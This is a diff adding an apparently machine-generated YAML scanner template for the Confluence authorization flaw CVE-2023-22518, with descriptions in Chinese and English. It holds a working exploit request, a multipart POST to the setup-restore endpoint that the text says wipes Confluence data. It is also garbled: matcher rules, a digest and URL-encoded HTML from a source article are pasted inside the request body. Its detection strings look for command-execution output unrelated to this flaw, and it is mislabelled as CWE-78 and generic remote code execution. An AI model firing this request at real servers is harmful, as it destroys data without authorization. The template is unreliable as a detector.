@@ -1,0 +1,144 @@
+Id:
+VulnIde: 'vuln-Tss-5237'
+Name: 'Confluence身份认证绕过(CVE-2023-22518)'
+CVEId: 'CVE-2023-22518'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/json/setup-restore.action'
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryT3yekvo0rGaL9QR7
+    PostData: |-
+      ------WebKitFormBoundaryT3yekvo0rGaL9QR7
+      Content-Disposition: form-data; name="buildIndex"
+      true
+      ------WebKitFormBoundaryT3yekvo0rGaL9QR7
+      Content-Disposition: form-data; name="file";filename="{{randstr}}.zip"
+      {{randstr}}
+      ------WebKitFormBoundaryT3yekvo0rGaL9QR7
+      Content-Disposition: form-data; name="edit"
+      Upload and import
+      ------WebKitFormBoundaryT3yekvo0rGaL9QR7--
+      matchers:
+      - type: dsl
+      dsl:
+      - "status_code == 200"
+      - "contains_all(body,'The zip file did not contain an entry', 'exportDescriptor.properties')"
+      condition: and
+      # digest: 4a0a00473045022074611cf8360af402eab4224903570e50569a0a115df2b5cbe092341e10b75748022100ea16e1b28f542368626bb141260ba18a0359147d652f99f0b26b4e89c79bf7dd:922c64590222798bb761d5b6d8e72950
+      %3C/pre%3E
+      %3Ch2%3E漏洞分析%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://xz.aliyun.com/t/12961
+      %3C/pre%3E
+      ## Confluence身份认证绕过(CVE-2023-22518)
+      未经身份验证的远程攻击者通过构造恶意请求可在一定程度绕过目标系统身份验证，并通过后台接口获得接管服务器的权限，最终可实现远程代码执行，由于攻击者无法泄露任何系统数据，因此不会影响机密性；但该漏洞利用会导致 Confluence 数据清空，对数据完整性产生不可逆的影响。请受影响用户尽快采取措施进行防护。
+      ## 影响版本
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Confluence身份认证绕过(CVE-2023-22518)
+  
+  【复现要点（语料节选）】
+  %3Ch2%3EConfluence身份认证绕过(CVE-2023-22518)%3C/h2%3E
+  %3Cp%3E未经身份验证的远程攻击者通过构造恶意请求可在一定程度绕过目标系统身份验证，并通过后台接口获得接管服务器的权限，最终可实现远程代码执行，由于攻击者无法泄露任何系统数据，因此不会影响机密性；但该漏洞利用会导致 Confluence 数据清空，对数据完整性产生不可逆的影响。请受影响用户尽快采取措施进行防护。%3C/p%3E
+  %3Ch2%3E影响版本%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EAtlassian confluence < 7.19.16
+  Atlassian confluence < 8.3.4
+  Atlassian confluence < 8.4.4
+  Atlassian confluence < 8.5.3
+  Atlassian confluence < 8.6.1
+  %3C/pre%3E
+  %3Ch2%3ECVE-2023-22518.yaml%3C/h2%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Eid: CVE-2023-22518
+  info:
+   name: Atlassian Confluence Server - Improper Authorization
+   author: iamnoooob,rootxharsh,pdresearch
+   severity: critical
+   description: |
+   All versions of Confluence Data Center and Server are affected by this unexploited vulnerability. There is no impact to confidentiality as an attacker cannot exfiltrate any instance data.
+   Atlassian Cloud sites are not affected by this vulnerability. If your Confluence site is accessed via an atlassian.net domain, it is hosted by Atlassian and is not vulnerable to this issue.
+   reference:
+   - https://confluence.atlassian.com/pages/viewpage.action?pageId=1311473907
+   - https://blog.projectdiscovery.io/atlassian-conflu
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-8136）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108136
+  https://confluence.atlassian.com/pages/viewpage.action?pageId=1311473907
+  https://jira.atlassian.com/browse/CONFSERVER-93142
+  https://nvd.nist.gov/vuln/detail/CVE-2023-22518
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Confluence身份认证绕过(CVE-2023-22518)
+    Description: |
+      【语料描述】Confluence身份认证绕过(CVE-2023-22518)
+      
+      【复现要点（语料节选）】
+      %3Ch2%3EConfluence身份认证绕过(CVE-2023-22518)%3C/h2%3E
+      %3Cp%3E未经身份验证的远程攻击者通过构造恶意请求可在一定程度绕过目标系统身份验证，并通过后台接口获得接管服务器的权限，最终可实现远程代码执行，由于攻击者无法泄露任何系统数据，因此不会影响机密性；但该漏洞利用会导致 Confluence 数据清空，对数据完整性产生不可逆的影响。请受影响用户尽快采取措施进行防护。%3C/p%3E
+      %3Ch2%3E影响版本%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EAtlassian confluence < 7.19.16
+      Atlassian confluence < 8.3.4
+      Atlassian confluence < 8.4.4
+      Atlassian confluence < 8.5.3
+      Atlassian confluence < 8.6.1
+      %3C/pre%3E
+      %3Ch2%3ECVE-2023-22518.yaml%3C/h2%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Eid: CVE-2023-22518
+      info:
+       name: Atlassian Confluence Server - Improper Authorization
+       author: iamnoooob,rootxharsh,pdresearch
+       severity: critical
+       description: |
+       All versions of Confluence Data Center and Server are affected by this unexploited vulnerability. There is no impact to confidentiality as an attacker cannot exfiltrate any instance data.
+       Atlassian Cloud sites are not affected by this vulnerability. If your Confluence site is accessed via an atlassian.net domain, it is hosted by Atlassian and is not vulnerable to this issue.
+       reference:
+       - https://confluence.atlassian.com/pages/viewpage.action?pageId=1311473907
+       - https://blog.projectdiscovery.io/atlassian-conflu
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-8136）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-8136)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-8136). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
